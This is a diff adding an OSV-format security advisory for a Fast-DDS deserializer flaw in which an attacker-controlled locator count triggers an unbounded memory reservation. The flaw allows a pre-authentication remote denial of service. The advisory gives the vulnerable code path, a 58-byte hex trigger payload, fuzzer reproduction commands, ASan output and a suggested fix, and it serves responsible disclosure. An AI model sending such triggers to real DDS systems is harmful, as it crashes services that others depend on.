@@ -1,0 +1,38 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-xrxr-g5wv-c3j6",
+  "modified": "2026-11-30T09:13:50Z",
+  "published": "2026-11-30T09:13:50Z",
+  "aliases": [
+    "CVE-2026-53589"
+  ],
+  "summary": "unbounded `LocatorList::reserve` in `RTPSEndpointQos` CDR deserializer triggers remote OOM",
+  "details": "### Summary\r\n\r\n`QosPoliciesSerializer<RTPSEndpointQos>::read_content_from_cdr_message` reads three sequential `uint32_t locators_size` values off the wire and calls `vector<Locator_t>::reserve(locators_size)` on each before any bound check. A single `locators_size = 0xFFFFFFFF` requests `0xFFFFFFFF * sizeof(Locator_t)` ≈ 120 GiB; ASan today reported `malloc(103079208960)` (96 GiB) on a 58-byte trigger. Reachable on default-config SEDP via `PID_RTPS_ENDPOINT` (0x8010) inside `DATA(w)` / `DATA(r)`. No DDS-Security required. Confirmed against `master @ 621f6d826`.\r\n\r\n### Details\r\n\r\n`src/cpp/fastdds/core/policy/QosPoliciesSerializer.hpp:1531-1561` - three identical blocks, one for each of `unicast_locator_list`, `multicast_locator_list`, `remote_locator_list`:\r\n\r\n```cpp\r\nuint32_t locators_size;\r\nbool valid = rtps::CDRMessage::readUInt32(cdr_message, &locators_size);\r\nqos_policy.unicast_locator_list.reserve(locators_size);     // unconditional, attacker-controlled\r\nfor (uint32_t i = 0; i < locators_size; ++i)\r\n{\r\n    rtps::Locator_t loc;\r\n    valid &= rtps::CDRMessage::read_locator(cdr_message, &loc);\r\n    qos_policy.unicast_locator_list.push_back(loc);\r\n}\r\n```\r\n\r\n`reserve(locators_size)` runs unconditionally. The `valid` flag from the `readUInt32` call isn't checked before reserve, and the size isn't bounded against `parameter_length`. Worse than the F1/F2-style `push_back` loops because the OOM hits on the first `reserve` instead of waiting for many `push_back` reallocs.\r\n\r\nNote: the `read_locator_list` helper in the same module (`src/cpp/rtps/messages/CDRMessage.cpp:307-322`) does the right thing (`check_available_data(msg, locator_list_size, PARAMETER_LOCATOR_LENGTH)` in `uint64_t` arithmetic before `reserve`). This site reimplements the same logic without the helper.\r\n\r\nReach: same SEDP path as the other QoS-policy bugs. UDP → `MessageReceiver::processCDRMsg` → DATA dispatch → `EDPBaseSUBListener::add_reader_from_change` (`EDPSimpleListeners.cpp:209-223`) → `ReaderProxyData::read_from_cdr_message` → `readParameterListfromCDRMsg` (`ParameterList.hpp:142`) → this site. Same via `EDPBasePUBListener` for `DATA(w)`.\r\n\r\nAffected versions: `master @ 621f6d826`, `v3.0.0`, `v2.14.0`.\r\n\r\n### PoC\r\n\r\nTrigger payload (58 bytes; sha256 `9e1f99c229fdd83a329e730b3609775bbab620bec7d850eb1403fc5b53847723`):\r\n\r\n```\r\n01 00 03 01 00 10 80 29 00 00 08 10 00 00 00 00\r\n00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\n00 10 01 1b 00 f7 ff 03 00 00 ff ff ff ff ff ff\r\nff 09 2f 00 00 00 00 ff 23 00\r\n```\r\n\r\nByte 0 (`0x01`) is the per-driver selector (`% 3 == 1` → `ReaderProxyData` branch). The remaining 57 bytes reach `ReaderProxyData::read_from_cdr_message`. Reproduces in 1 input via a libFuzzer harness wrapping that function; driver source available on request.\r\n\r\nBuild/run shape (existing OSS-Fuzz `fast-dds` pipeline; save the trigger to a file and adapt the path):\r\n\r\n```\r\npython3 infra/helper.py build_fuzzers fast-dds /path/to/Fast-DDS\r\ndocker run --rm -v $PWD/build/out/fast-dds:/out \\\r\n  -v /path/to/trigger:/testcase \\\r\n  --entrypoint /out/fuzz_proxy_cdr gcr.io/oss-fuzz-base/base-runner:latest \\\r\n  -runs=1 -rss_limit_mb=1500 /testcase\r\n```\r\n\r\nASan top frames against `master @ 621f6d826`:\r\n\r\n```\r\n==1== ERROR: libFuzzer: out-of-memory (malloc(103079208960))\r\n  #13 std::vector<Locator_t>::reserve                                          vector.h:1109\r\n  #14 LocatorList::reserve                                                     LocatorList.hpp:259\r\n  #15 QosPoliciesSerializer<RTPSEndpointQos>::read_content_from_cdr_message    QosPoliciesSerializer.hpp:1554\r\n  #16 read_from_cdr_message                                                    QosPoliciesSerializer.hpp:80\r\n  #17 (lambda)                                                                 ReaderProxyData.cpp:1321\r\n  #18 readParameterListfromCDRMsg<...>                                         ParameterList.hpp:142\r\n  #19 ReaderProxyData::read_from_cdr_message                                   ReaderProxyData.cpp:1376\r\n```\r\n\r\n### Impact\r\n\r\nPre-auth single-message DoS, default config. Crash on the first `reserve` request, before any `push_back` loop runs. \r\n\r\nSuggested fix: route through the existing `read_locator_list` helper instead of inlining a hand-rolled count + reserve + loop. If keeping the inline shape, bound `locators_size` against the remaining bytes:\r\n\r\n```cpp\r\nuint32_t locators_size = 0;\r\nif (!rtps::CDRMessage::readUInt32(cdr_message, &locators_size) ||\r\n    locators_size > (cdr_message->length - cdr_message->pos) / PARAMETER_LOCATOR_LENGTH)\r\n{\r\n    return false;\r\n}\r\nqos_policy.unicast_locator_list.reserve(locators_size);\r\n```\r\n\r\nRepeat for the multicast and remote blocks at `:1543` and `:1553`. (The `:1563` `readUInt32` is for `external_locator_list` which is currently a no-op; it's fine.)",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "fastdds"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "last_affected": "3.6.2"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/eProsima/Fast-DDS/security/advisories/GHSA-xrxr-g5wv-c3j6"
+    }
+  ]
+}
